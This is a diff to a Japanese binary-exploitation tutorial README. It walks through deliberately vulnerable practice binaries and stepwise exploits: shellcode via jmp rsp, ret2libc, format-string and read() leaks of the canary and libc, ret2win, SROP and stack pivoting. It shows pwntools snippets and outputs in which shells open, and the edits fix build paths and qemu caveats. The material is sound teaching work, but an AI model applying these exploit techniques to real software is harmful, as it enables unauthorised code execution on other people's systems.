@@ -422,6 +422,17 @@ $ cat /proc/sys/kernel/randomize_va_space
 台帳（`levels_x64/registry.py`）は 21 段階で、`Lv10` は欠番です（講義10「ret2libc」は `Lv3` が兼ねる）。
 全体の対応表は 5.27、段階の一覧は `./exploit_x64.py --list` で出ます。
 
+> ⚠️ **この章のコマンドは `x64/` のバイナリを使います。最初に `make x64` を1回走らせてください。**
+> 段階は `x64/hello_vuln` のような `x64/` の中を開きます（`x64qemu.py`）。`make hello_vuln` は
+> **ホストの `cc` でリポジトリ直下に作る**ので、x64 の段階はそれを見ません（実測: `x64/` が無い状態で
+> `make hello_vuln` のあと `./exploit_x64.py --level Lv1` を叩くと `FileNotFoundError` で rc=1。
+> `x64/hello_vuln` が既にあれば、その古い成果物を開いて走ってしまいます）。`make x64` は
+> `x86_64-linux-gnu-gcc` で `x64/` にクロスビルドするので、ホストの aarch64 バイナリは壊しません。
+>
+> x86_64 以外のホストでは x64 の段階は qemu 越しに走ります。**Lv1 だけは qemu では実演できません**
+> （qemu-user はゲストのスタックを `rw-` にマップするので `-z execstack` が効かない。実測 SIGSEGV）。
+> ネイティブの x86_64 なら Lv1 も通ります。
+
 ここからが本編です。まずは題材 `hello.c`（`buf` の溢れ）のままで、**ソースには手を加えずビルドオプションだけ**を変えて防御を 1 段ずつ強くしていきます（レベル1〜4）。レベル5 からは、**防御はそのままでバグの種類を差し替えて**いきます（書式文字列 → `read()` → グローバル配列）。
 （一部のレベルでは、現実の規模のプログラムなら必ず持っている ROP ガジェットを、補助ファイル [`gadgets.S`](./gadgets.S) で供給します。）
 
@@ -433,10 +444,10 @@ $ cat /proc/sys/kernel/randomize_va_space
 まず防御を全部外したバイナリ `hello_vuln` を作ります。
 
 ```console
-$ make hello_vuln
-cc -fno-stack-protector -no-pie -z execstack -O0 -g -o hello_vuln hello.c
+$ make x64
+built: hello hello_vuln hello_vuln_aslr ...
 
-$ checksec --file=./hello_vuln
+$ checksec --file=./x64/hello_vuln
 RELRO         STACK CANARY      NX            PIE
 Partial RELRO No canary found   NX disabled   No PIE
 ```
@@ -448,18 +459,22 @@ Partial RELRO No canary found   NX disabled   No PIE
 リターンアドレスを上書きするまで何バイト必要かを、**循環パターン (cyclic)** で一発特定します。
 
 ```console
-$ python3 -c 'from pwn import *; open("pattern.txt","wb").write(cyclic(600))'
-$ gdb -q -batch -ex 'run < pattern.txt' -ex 'x/gx $rsp' ./hello_vuln
+$ /usr/bin/python3 -c 'from pwn import *; open("pattern.txt","wb").write(cyclic(600))'
+$ gdb -q -batch -ex 'run < pattern.txt' -ex 'x/gx $rsp' ./x64/hello_vuln
 ...
 Program received signal SIGSEGV, Segmentation fault.
 0x000000000040119f in main ()            # main の `ret` 命令でクラッシュ
 0x7fffffffdf28: 0x6361617263616171       # ret が飛ぼうとした値（=リターンアドレスに載った値）
 
-$ python3 -c 'from pwn import *; print(cyclic_find(0x6361617263616171 & 0xffffffff))'
+$ /usr/bin/python3 -c 'from pwn import *; print(cyclic_find(0x6361617263616171 & 0xffffffff))'
 264
 ```
 
 **オフセット = 264 バイト**（`buf[256]` ＋ 保存 RBP の 8 バイト）。その直後がリターンアドレスです。
+
+> 🔧 `x64/hello_vuln` は **x86_64 のバイナリ**です。aarch64 ホストの `gdb` は x86_64 を読めないので、
+> `gdb-multiarch` を使ってください（`gdb-multiarch -q -batch -ex 'set architecture i386:x86-64' ...`）。
+> 素の `gdb` で開くと `[Inferior 1 exited normally]` になり、`$rsp` も見えません（実測）。
 
 > 上の `$rsp` と 264 は x86_64 の話です。**aarch64 では同じ手順がそのままは通りません。**
 > 理由はフレームの並びで、aarch64 の prologue は `stp x29, x30, [sp, #-272]!` なので
@@ -508,7 +523,7 @@ NX が無効なので、buf に置いたシェルコードを実行できます�
 [`levels_x64/lv01_shellcode.py`](./levels_x64/lv01_shellcode.py) が組み立てを全部やってくれます（要点）。
 
 ```python
-io = process("./hello_vuln", aslr=False)   # レベル1は検証簡略化のため ASLR 無効
+io = process("./x64/hello_vuln", aslr=False)   # レベル1は検証簡略化のため ASLR 無効
 libc = io.libc
 jmp_rsp = find_jmp_rsp(libc)               # 空白バイトを含まない jmp rsp を選ぶ
 shellcode = asm(shellcraft.execve("/bin/sh",
@@ -527,6 +542,13 @@ $ ./exploit_x64.py --level Lv1
 ```
 
 `id` / `hostname` が動き、`/bin/sh` を起動できました。🎉
+
+> ⚠️ **この出力はネイティブの x86_64 ホストでの実測です。** aarch64 ホスト（qemu 越し）では
+> `./exploit_x64.py --level Lv1` は **`RESULT: Lv1 FAIL`** になります（実測）。qemu-user がゲストの
+> スタックを `rw-` にマップするので `-z execstack` を再現できず、シェルコードが SIGSEGV します。
+> **段階の欠陥ではなく qemu の制約**なので、`verify_x64.sh` もこの段階だけ SKIP 扱いにしています
+> （`SKIP Lv1: qemu-user はゲストのスタックを rw- でマップするため…`）。ネイティブ x86_64 の CI
+> ジョブでは Lv1 も PASS します。
 
 > 📝 **コラム：`scanf("%s")` 由来の 2 つの制約**（以降ずっと効いてきます）
 > 1. ペイロードは `scanf` が読む 1 トークン。**空白バイト**（`0x09 0x0a 0x0b 0x0c 0x0d 0x20`）を含むとそこで切れる
@@ -554,7 +576,7 @@ $ ./exploit_x64.py --level Lv1
 `gadgets.S` に `jmp rsp` を入れれば、`-no-pie` なので**そのアドレスは固定**。すると**libc もスタックのアドレスも一切知らずに**シェルコードへ飛べます。
 
 ```console
-$ make hello_vuln_aslr     # hello.c + gadgets.S を no-pie / execstack でリンク
+$ make x64                                  # この章の題材は x64/ にまとめて作る
 $ cat /proc/sys/kernel/randomize_va_space   # ← 2 のまま（ASLR 有効）
 2
 $ ./exploit_x64.py --level Lv2
@@ -574,8 +596,8 @@ NX を有効にすると、スタックのシェルコードは実行できず�
 残る道は **libc のアドレスをリークして ret2libc**。NX を有効にしたバイナリを用意します（`-z execstack` を外すだけ）。
 
 ```console
-$ make hello_vuln_nx
-$ checksec --file=./hello_vuln_nx     # NX enabled / No canary / No PIE
+$ make x64
+$ checksec --file=./x64/hello_vuln_nx     # NX enabled / No canary / No PIE
 ```
 
 #### 1 段目：libc アドレスをリークする（成功する）
@@ -590,9 +612,11 @@ $ checksec --file=./hello_vuln_nx     # NX enabled / No canary / No PIE
 リークからベースを出して ret2libc まで通すのは Lv3（`--level Lv3`）の経路です。Lv2 は「固定アドレスのガジェットだけで、ASLR 有効のまま通る」ことを示す段階で、リークは使いません（`levels_x64/lv02_aslr.py` にリーク用の補助関数は置いていません）。
 
 ```console
-$ ./exploit_x64.py --level Lv2
-[+] leaked puts = 0x7c94cba8eb40
-[+] libc base   = 0x7c94cb400000  (page-aligned: True)
+$ ./exploit_x64.py --level Lv5          # リークは Lv5 の出力で見える
+[+] leaked canary = 0x1e15f87c16745200
+[+] libc base     = 0xe614cc600000
+
+# Lv2 自身はリークを出しません（`levels_x64/lv02_aslr.py` は固定ガジェットだけを使う経路）
 ```
 
 #### 2 段目：2 つの壁を越えて対話シェルへ
@@ -693,10 +717,10 @@ printf(buf);           // この版（hello_fmt.c）：buf 自身が書式文字
                           ┌─────────────┐
                   %39$ → │ カナリア      │ → 0x....4800  (末尾 00 が目印)
                           ├─────────────┤
-                  %41$ → │ libc 戻り番地 │ → 0x7c94cba8eb40
+                  %41$ → │ libc 戻り番地 │ → 0xe614cc62a601
                           └─────────────┘
                                  │
-        libc_base = 0x7c94cba8eb40 − 0x2a601 = 0x7c94cb400000  （ASLR 突破）
+        libc_base = 0xe614cc62a601 − 0x2a601 = 0xe614cc600000  （ASLR 突破）
 ```
 
 1. `%N$p` でスタックを覗き、**カナリア（`%39$`）と libc 戻りアドレス（`%41$`）をリーク**（`libc_base = 戻り − 0x2a601`）。ループのおかげで EOF 無しに何度でも読めます。
@@ -715,7 +739,7 @@ printf(buf);           // この版（hello_fmt.c）：buf 自身が書式文字
 ```
 
 ```console
-$ make hello_fmt && ./exploit_x64.py --level Lv5     # cc -Wall（防御フル）
+$ ./exploit_x64.py --level Lv5                        # hello_fmt（防御フル）
 [+] leaked canary = 0x2e948795c5372b00
 [+] libc base     = 0x7fe22b000000
 [+] デフォルト防御フル(Canary/NX/PIE/Full RELRO/ASLR)を破って得たシェル:
@@ -745,7 +769,7 @@ buf の末尾に NUL を置かずに溢れさせると `printf("%s")` がカナ�
 [`levels_x64/lv06_read_leak.py`](./levels_x64/lv06_read_leak.py) は、これでカナリアと libc をリークし ret2libc します。
 
 ```console
-$ make hello_read && ./exploit_x64.py --level Lv6
+$ ./exploit_x64.py --level Lv6
 [+] leaked canary = 0x294d5f9aae3d4800
 [+] libc base     = 0x781991e00000
 [+] 書式文字列バグ無し・read() の非 NUL 終端だけでデフォルト防御フルを破ったシェル:
@@ -839,7 +863,7 @@ chain: pop rdi | "/bin/sh" | pop rsi | argv | pop rdx | 0 | pop rax | 59 | sysca
 
 ```console
 $ ./exploit_x64.py --level Lv20
-main=0x4017c5 binsh=0x4b00d0 argv=0x4b00f8 syscall=0x401825 payload=352B
+main=0x4017c5 binsh=0x4b00d0 argv=0x4b00f8 syscall=0x401834 payload=352B
 uid=1001(takano32) gid=1001(takano32) groups=...
 STATIC_X64_OK
 STATIC_SYSCALL_LV20
@@ -866,7 +890,7 @@ middle の leave : rsp ← rbp(= stage)。pop rbp で stage[0:8]、ret で stage
 
 ```console
 $ ./exploit_x64.py --level Lv16
-stage=0x4040b0 vuln=0x401136 middle=0x401167 syscall=0x4011c4
+stage=0x4040b0 vuln=0x401136 middle=0x401167 syscall=0x4011d3
 uid=1001(takano32) gid=1001(takano32) groups=...
 PIVOT_X64_OK
 PIVOT_LV16
@@ -1042,12 +1066,14 @@ index? PWNED_IDX_X64_LV23
 | `gets(buf)` | 危険関数 `gets` を使いたい | **GCC 15 / C23 がコンパイル拒否**（言語側で根絶済み） |
 
 ```console
-$ make hello_win && ./exploit_x64.py --level Lv7
+$ ./exploit_x64.py --level Lv7
 [+] ... PWNED_RET2WIN / uid=... / SHELL_VIA_RET2WIN / win() 到達 & シェル: True
 
-$ python3 -c 'print("A"*5000)' | ./hello_safe     # → 正常終了（1 回の読み取りは 255 文字）
-$ python3 -c 'print("A"*5000)' | ./hello_global    # → 正常終了（落ちない＝溢れていない、ではない）
-$ python3 -c 'print("A"*20000)' | ./hello_global   # → malloc(): corrupted top size で abort（実測）
+$ python3 -c 'print("A"*5000)' | ./x64/hello_safe     # → 正常終了（1 回の読み取りは 255 文字）
+$ python3 -c 'print("A"*5000)' | ./x64/hello_global    # → 正常終了（落ちない＝溢れていない、ではない）
+$ python3 -c 'print("A"*20000)' | ./x64/hello_global   # → malloc(): corrupted top size で abort（実測）
+# x86_64 以外のホストでは `qemu-x86_64 -L /usr/x86_64-linux-gnu` を頭に付ける
+# （`-L` を忘れると `Could not open '/lib64/ld-linux-x86-64.so.2'` で rc=255。実測）
 ```
 
 > ℹ️ **補足**：ret2win は「PIE/カナリア無効」が前提。デフォルトの PIE 有効なら `win` のアドレスも毎回変わるので、結局リークが要ります。
@@ -1740,22 +1766,23 @@ qemu 越し）は 22/23 で、SKIP は Lv14（SROP）の1つだけ（Lv23 追加
 $ make                 # hello（防御フル・通常ビルド）
 $ ./hello              # 標準入力を echo するだけ
 
+# x64 の段階は `x64/` のバイナリを使う。**先に1回 make x64**（`make hello_vuln` は
+# ホストの cc でリポジトリ直下に作るので、x64 の段階はそれを見ない）
+$ make x64                                             # x64 は x64/ に作る
+
 # レベル1〜3（緩和策を段階的に有効化）
-$ make hello_vuln      && ./exploit_x64.py --level Lv1            # L1: 緩和策なし
-$ make hello_vuln_aslr && ./exploit_x64.py --level Lv2       # L2: ASLR 有効（突破口A）
-$ ./exploit_x64.py --level Lv2                        #     libc リークだけ確認
-$ make hello_vuln_nx   && ./exploit_x64.py --level Lv3  # L3: NX も有効（対話シェル）
+$ ./exploit_x64.py --level Lv1            # L1: 緩和策なし（x86_64 以外のホストでは SKIP）
+$ ./exploit_x64.py --level Lv2            # L2: ASLR 有効（突破口A）
+$ ./exploit_x64.py --level Lv3            # L3: NX も有効（対話シェル）
 
 # レベル4〜6（デフォルト防御フル）
-$ ./exploit_x64.py --level Lv4                            # L4: リーク口が無く不可
-$ make hello_fmt  && ./exploit_x64.py --level Lv5             # L5: 書式文字列バグ→陥落
-$ make hello_read && ./exploit_x64.py --level Lv6            # L6: read() →陥落
+$ ./exploit_x64.py --level Lv4            # L4: リーク口が無く不可
+$ ./exploit_x64.py --level Lv5            # L5: 書式文字列バグ→陥落
+$ ./exploit_x64.py --level Lv6            # L6: read() →陥落
 
 # 番外
-$ make hello_win && ./exploit_x64.py --level Lv7              # ret2win
-$ make variants                                         # 検証用を一括ビルド
-$ python3 -c 'print("A"*5000)' | ./hello_safe           # 溢れない（正常終了）
-$ make x64                                             # x64 は x64/ に作る
+$ ./exploit_x64.py --level Lv7            # ret2win
+$ python3 -c 'print("A"*5000)' | ./x64/hello_safe       # 溢れない（正常終了）
 $ python3 -c 'print("A"*5000)' | ./x64/hello_global     # 正常終了（落ちない）
 $ python3 -c 'print("A"*20000)' | ./x64/hello_global    # malloc(): corrupted top size（rc=134）
 
@@ -1914,7 +1941,7 @@ AArch64 版（5 章）:
 - **`br sp` は書けない**。`br` は汎用レジスタしか取れず SP を渡せない。`mov x16, sp ; br x16` の2命令にした
 - **`mov x0, #1` / `mov x8, #93` が `scanf` に食われる**。前者は `0xd2800020` で LSB が `0x20`、後者は `0xd2800ba8` で `0x0b`。`eor` + `add`、`add x8, x8, #29` で回避した
 - **PAC / BTI はこの箱では扱えない**。`-mbranch-protection=pac-ret` は通り `paciasp` も入るが、CPU が未対応（`HWCAP 0x119fff`、PACA ビットなし、`HWCAP2 0x0`）なので命令は NOP になる。「署名が効いて落ちる」様子は見せられない
-- **pwntools は全大文字の引数を勝手に食べる。** `pwnlib.args` は `sys.argv` から「大文字と数字だけの識別子」を取り除く（`LOG_LEVEL=debug` のような設定を想定している）。段階名 `SROP` を `--level SROP` と渡すと、argparse に届く前に消えて `error: argument --level: expected one argument` になる。`--level=SROP` のように `=` で繋ぐか、小文字（`srop`）で渡す。`normalize()` は大文字小文字を吸収するので `--level=srop` で通る
+- **pwntools は全大文字の引数を勝手に食べる。** `pwnlib.args` は `sys.argv` から「大文字と数字だけの識別子」を取り除く（`LOG_LEVEL=debug` のような設定を想定している）。段階名 `SROP` を `--level SROP` と渡すと、argparse に届く前に消えて `error: argument --level: expected one argument` になる。**`--level=SROP` も `--level=srop` も通りません**（実測: 前者は `未知の段階: SROP`、後者は `未知の段階: srop`。`normalize()` に `srop` の別名が無いため）。**SROP は x64 では `Lv14`** なので、`--level 14` か `--level=Lv14` を使ってください（数字は pwnlib に食べられません。実測 `--level 14` = `RESULT: Lv14 PASS`）
 - **Intel CET（シャドースタック / IBT）も CI の x64 runner では実演できない**（実測、run 39458834296）。`cet_probe.c` で測ると、CPU は SHSTK を持っている（`cpuid` の CET_SS=1）のに、カーネルが公開していない（`AT_HWCAP2 = 0x2` で SHSTK ビットが無い）。`arch_prctl(ARCH_SHSTK_STATUS)` は成功するが `status=0` で、shadow stack は有効にならない。`-fcf-protection=full` を付けたバイナリには `GNU_PROPERTY` の `IBT, SHSTK` と `endbr64` 22 個が入るのに、実行時に守られない — 「バイナリ側の準備」と「実際に守られるか」は別物だという良い例。IBT は CPU 側も 0
 - **Lv6 を一度「再現しない」と誤判定した**。送信長を1条件だけ見て結論していた。257 バイトで LSB を潰す条件を試すと 7 バイト漏れる
 
@@ -1950,9 +1977,9 @@ $ # root が無い環境は §3 の代案を見てください
 $ sudo apt install -y qemu-user qemu-user-binfmt \
       gcc-x86-64-linux-gnu libc6-dev-amd64-cross binutils-x86-64-linux-gnu gdb-multiarch
 
-$ make CC=x86_64-linux-gnu-gcc variants          # hello などが x86-64 になる
-$ file hello                                     # ELF 64-bit LSB pie executable, x86-64
-$ qemu-x86_64 -L /usr/x86_64-linux-gnu ./hello   # ← -L が要る
+$ make x64                                       # x64/ にクロスビルドする（これが正）
+$ file x64/hello                                 # ELF 64-bit LSB pie executable, x86-64
+$ qemu-x86_64 -L /usr/x86_64-linux-gnu ./x64/hello   # ← -L が要る
 $ x86_64-linux-gnu-gcc -static -o hello_x64 hello.c && ./hello_x64   # static なら binfmt で直接動く
 ```
 
@@ -2171,7 +2198,8 @@ A*264 | pop rax | 15 | syscall ; ret | sigframe
 **1. `cs`/`ss` を入れないと qemu 本体が落ちる。** pwntools の `SigreturnFrame` は `cs`/`ss` を 0 のままにするので、自分でバイトを置く（`0x33` / `0x2b`）。0 のままだと `restore_sigcontext()` → `cpu_x86_load_seg(R_SS, 3)` → `helper_load_seg()` が `#GP`(13) を上げ、`cpu_loop_exit_restore()` が syscall ハンドラの途中で longjmp して `g_assert(cpu == current_cpu)` に当たる。
 
 ```
-$ qemu-x86_64 ./x64/hello_srop < payload      # cs=0, ss=0 のフレーム
+$ qemu-x86_64 -L /usr/x86_64-linux-gnu ./x64/hello_srop < payload   # cs=0, ss=0 のフレーム
+# ↑ `-L` を忘れると libc が見つからず rc=255 で、主眼の assertion に届かない（実測）
 ERROR:accel/tcg/cpu-exec.c:515:cpu_exec_longjmp_cleanup:
   assertion failed: (cpu == current_cpu)
 Aborted
